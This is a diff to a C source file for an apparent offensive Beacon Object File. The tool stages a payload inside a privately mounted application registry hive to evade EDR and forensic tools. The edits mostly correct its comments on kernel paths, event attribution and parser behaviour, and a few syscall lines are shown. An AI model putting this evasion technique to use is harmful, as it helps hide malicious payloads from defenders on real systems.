@@ -5,18 +5,27 @@
  *   (1) NtLoadKeyEx with REG_APP_HIVE|REG_PROCESS_PRIVATE|REG_HIVE_NO_RM
  *       mounts an invisible hive namespace under \Registry\A\ that no
  *       other process including EDR can enumerate or access.
- *   (2) REG_BINARY values >= 16,345 bytes trigger hive v1.5 big-data
- *       cell format ("db" cells) which breaks most forensic parsers
- *       including yarp and python-registry.
- *   (3) NtFlushKey persists dirty hive pages to the backing file with
- *       write context attributed to the System process (PID 4) via
- *       CmpAttachToRegistryProcess -> KeStackAttachProcess(CmpRegistryMachine).
+ *   (2) REG_BINARY values >= 16,345 bytes trigger the hive v1.4+
+ *       big-data cell format ("db" cells). Established hive parsers
+ *       (regedit, Registry Explorer, yarp, python-registry) read db
+ *       cells; only a triage parser without db support reads the db
+ *       header instead of the payload.
+ *   (3) NtFlushKey persists dirty hive data to the backing file and
+ *       its .LOG1/.LOG2 logs while the calling thread is attached to the
+ *       Registry process (a separate minimal process, not System and not
+ *       PID 4) via CmpAttachToRegistryProcess ->
+ *       KeStackAttachProcess(CmpRegistryProcess+0x8). The thread still
+ *       belongs to the calling process; the process an EDR reports for
+ *       these writes depends on how it resolves the I/O requestor.
  *       No new IRP_MJ_CREATE fires (existing file handle reused).
  *
  * Zero ETW-TI events across the entire chain.
  * Zero privilege requirements (no SeRestore, no SeBackup).
- * Process-private namespace prevents usermode EDR enumeration.
- * File writes attributed to System (PID 4), not the calling process.
+ * Application-hive namespace (\Registry\A) prevents other processes
+ *   from opening these keys by name; kernel registry callbacks still
+ *   receive every operation on the hive.
+ * The flush I/O runs with the thread attached to the Registry process,
+ *   not through a file API call by the calling process.
  *
  * Modes:
  *   0 = stage:    write payload to a hive-backed file
@@ -119,8 +128,12 @@ typedef struct {
  *
  * REG_APP_HIVE: bypasses SeRestorePrivilege check (kernel verified at
  *   CmLoadDifferencingKey+0xad1: test r12_2, 0x10 -> skip privilege).
- * REG_PROCESS_PRIVATE: hive keys visible only to the loading process.
- * REG_HIVE_NO_RM: disables Resource Manager / transactions.
+ * REG_PROCESS_PRIVATE: the hive cannot be mounted by any other process
+ *   while in use (winnt.h). Name-based visibility is governed by
+ *   REG_APP_HIVE / the \Registry\A namespace, not by this flag.
+ * REG_HIVE_NO_RM: requests no KTM Resource Manager. For an application
+ *   hive this has no effect: registry transactions are always disabled
+ *   for app hives, so no .blf/.regtrans-ms files are created either way.
  */
 #define HIVEDROP_FLAGS  0x130u
 
@@ -305,7 +318,7 @@ static void build_minimal_hive(BYTE *buf)
      * Layout:                                                               *
      *   [+00] LONG  CellSize = -88 (allocated)                             *
      *   [+04] WORD  Signature "nk"                                         *
-     *   [+06] WORD  Flags (KEY_HIVE_ENTRY=0x04 | KEY_NO_DELETE=0x20)       *
+     *   [+06] WORD  Flags (KEY_HIVE_ENTRY=0x04 | KEY_COMP_NAME=0x20)      *
      *   [+08] QWORD LastWriteTime                                          *
      *   [+10] DWORD AccessBits                                             *
      *   [+14] DWORD Parent (0xFFFFFFFF = none)                             *
@@ -559,12 +572,14 @@ void go(char *args, int len)
      *   1. Create minimal hive v1.5 backing file on disk.
      *   2. NtLoadKeyEx(0x130) -> invisible process-private namespace.
      *   3. NtSetValueKey REG_BINARY (>= 16345 bytes triggers big-data).
-     *   4. NtFlushKey -> dirty pages written to disk via System (PID 4).
+     *   4. NtFlushKey -> dirty data written to disk while the thread is
+     *      attached to the Registry process (not System, not PID 4).
      *   5. Unload.
      *
      * ETW-TI: NONE across all steps.
-     * Minifilter: IRP_MJ_CREATE (file create), IRP_MJ_WRITE at flush
-     *   attributed to System, NO IRP_MJ_CREATE at flush (handle reused).
+     * Minifilter: IRP_MJ_CREATE (file create) from the operator,
+     *   IRP_MJ_WRITE at flush issued while attached to the Registry
+     *   process, NO IRP_MJ_CREATE at flush (handle reused).
      * ============================================================== */
     if (mode == 0) {
         PVOID  hiveBuf  = NULL;
@@ -651,8 +666,10 @@ void go(char *args, int len)
 
         /* 8. NtSetValueKey -- write payload as REG_BINARY.
          * Values >= 16345 bytes (0x3FD9) trigger big-data cell format
-         * (CmpSetValueDataNew checks HHIVE+0xE0 >= 4 AND size >= 0x3FD9).
-         * Big-data "db" cells break most forensic hive parsers. */
+         * (CmpSetValueDataNew checks HHIVE.Version (offset 0xE0 in the
+         * build 26100 listings) >= 4 AND size >= 0x3FD9).
+         * Established parsers read db cells; only a triage parser without
+         * db support reads the db header instead of the data. */
         {
             wchar_t   vn[2];
             BOF_USTR  vnUs;
@@ -675,12 +692,15 @@ void go(char *args, int len)
 
         /* 9. NtFlushKey -- persist dirty cells to backing file.
          * Kernel path: NtFlushKey -> CmpAttachToRegistryProcess(&var)
-         *   -> KeStackAttachProcess(CmpRegistryMachine, ...)
+         *   -> KeStackAttachProcess(CmpRegistryProcess+0x8, ...)
          *   -> CmpFlushHive(hive, 0)
          *   -> CmpDetachFromRegistryProcess(&var)
          *
-         * All disk I/O executes in the System process context (PID 4).
-         * Minifilter sees IRP_MJ_WRITE from System, not from us.
+         * The disk I/O runs with the thread attached to the Registry
+         * process (a separate minimal process, not System/PID 4); the
+         * thread still belongs to the calling process.
+         * Minifilter sees IRP_MJ_WRITE to the already-open hive/log files,
+         * the same path a normal registry flush takes.
          * No new IRP_MJ_CREATE: the existing file handle is reused.
          * No privilege requirement (kernel uses access=0 for handle check). */
         st = ISYSCALL1(&sc_fk, hRoot);
